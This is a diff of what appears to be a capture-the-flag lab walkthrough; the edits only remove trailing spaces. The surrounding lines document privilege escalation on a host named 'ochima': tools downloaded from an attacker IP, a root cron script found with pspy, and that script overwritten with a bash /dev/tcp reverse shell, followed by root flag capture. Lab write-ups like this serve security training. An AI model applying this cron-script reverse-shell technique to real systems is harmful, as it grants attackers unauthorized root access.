@@ -39,7 +39,7 @@ Retrieved the `local.txt` flag:
 
 ```
 snort@ochima:/opt/maltrail-0.53$ cd ~
-snort@ochima:~$ cat local.txt 
+snort@ochima:~$ cat local.txt
 3403e329658ec4493e57182002f3c1e3
 ```
 
@@ -63,7 +63,7 @@ snort@ochima:/tmp$ which wget
 Downloaded and ran `linpeas.sh`:
 
 ```
-snort@ochima:/tmp$ chmod +x linpeas.sh 
+snort@ochima:/tmp$ chmod +x linpeas.sh
 snort@ochima:/tmp$ ./linpeas.sh
 ```
 
@@ -77,7 +77,7 @@ Searched online for the `/usr/bin/write.ul` SGID binary — it is the `write` ut
 Examined `/home/snort/etc_backup.tar` permissions:
 
 ```
-snort@ochima:/tmp$ ls -al ~/etc_backup.tar 
+snort@ochima:/tmp$ ls -al ~/etc_backup.tar
 -rw-r--r-- 1 root root 3829760 Dec  2 12:49 /home/snort/etc_backup.tar
 ```
 
@@ -88,12 +88,12 @@ Ran `pspy64` to monitor for scheduled processes. Downloaded it from the attacker
 ```
 snort@ochima:/tmp$ wget http://192.168.45.208:80/linux/enum/pspy64
 
-snort@ochima:/tmp$ chmod +x pspy64 
-snort@ochima:/tmp$ ./pspy64 
+snort@ochima:/tmp$ chmod +x pspy64
+snort@ochima:/tmp$ ./pspy64
 ...
-2026/12/02 12:51:01 CMD: UID=0     PID=105106 | /bin/bash /var/backups/etc_Backup.sh 
-2026/12/02 12:51:01 CMD: UID=0     PID=105105 | /bin/sh -c /var/backups/etc_Backup.sh 
-2026/12/02 12:51:01 CMD: UID=0     PID=105107 | tar -cf /home/snort/etc_backup.tar /etc 
+2026/12/02 12:51:01 CMD: UID=0     PID=105106 | /bin/bash /var/backups/etc_Backup.sh
+2026/12/02 12:51:01 CMD: UID=0     PID=105105 | /bin/sh -c /var/backups/etc_Backup.sh
+2026/12/02 12:51:01 CMD: UID=0     PID=105107 | tar -cf /home/snort/etc_backup.tar /etc
 ```
 
 - `/bin/bash /var/backups/etc_Backup.sh` is executed by `root` every minute.
@@ -111,7 +111,7 @@ Modified `/var/backups/etc_Backup.sh` to include a reverse shell payload:
 
 ```
 snort@ochima:/tmp$ nano /var/backups/etc_Backup.sh
-#! /bin/bash 
+#! /bin/bash
 bash -i >& /dev/tcp/192.168.45.208/8338 0>&1
 ```
 
@@ -126,7 +126,7 @@ Retrieved the `proof.txt` flag:
 
 ```
 root@ochima:~# cd /root
-root@ochima:~# cat proof.txt 
+root@ochima:~# cat proof.txt
 a2bd753d2da58c8c7620ba567f6ecd37
 ```
 
